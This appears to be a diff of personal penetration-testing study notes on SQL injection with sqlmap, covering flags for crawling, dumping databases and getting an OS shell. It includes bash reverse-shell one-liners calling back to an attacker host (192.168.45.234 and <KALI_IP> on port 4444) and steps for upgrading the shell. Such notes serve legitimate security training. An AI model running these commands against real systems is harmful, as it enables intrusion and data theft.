@@ -107,4 +107,43 @@ bash -i >& /dev/tcp/192.168.45.234/4444 0>&1
 
 note 
 >if the injection site is redirected use the original? (no idea why)
+>for mssql targets specify schema when its not under dbo
+>burpsuite does not update with hosts
 
+SQLmap
+- `--froms` : check for forms and test them
+- `--crawl=x` : check for injections points by crawling through web pages
+- `--batch` : non interactive mode (just yes to everything)
+-  `--banner or -b` : dbms banner ( reveals information )
+- input
+	- get
+		- `-p` - specify param
+	- post
+		- use burpsuite to intercept
+		- copy request
+		- `-r` (request.txt) - specify request
+	- misc
+		- `--dbms` : set database type
+			- MySQL
+			- MMSQL
+			- PostgreSQL
+			- Oracle
+			- SQLite
+			- MariaDB
+- output
+	- `--dump` : extract data
+	- `-D` : state database in comma sep format
+	- `-T` : saa but table
+	- `-C` : saa but column
+- webshell
+	- `--os-shell` - create shell
+	- `--os-cmd` - execute command
+	- `--web-root` - provide website root directory
+>note
+>generating linux shells
+>os-shell> bash -c 'bash -i >& /dev/tcp/<KALI_IP>/4444 0>&1'
+>python3 -c 'import pty; pty.spawn("/bin/bash")'
+> export TERM=xterm
+> ctrl z
+> stty raw -echo; fg
+> enter x2
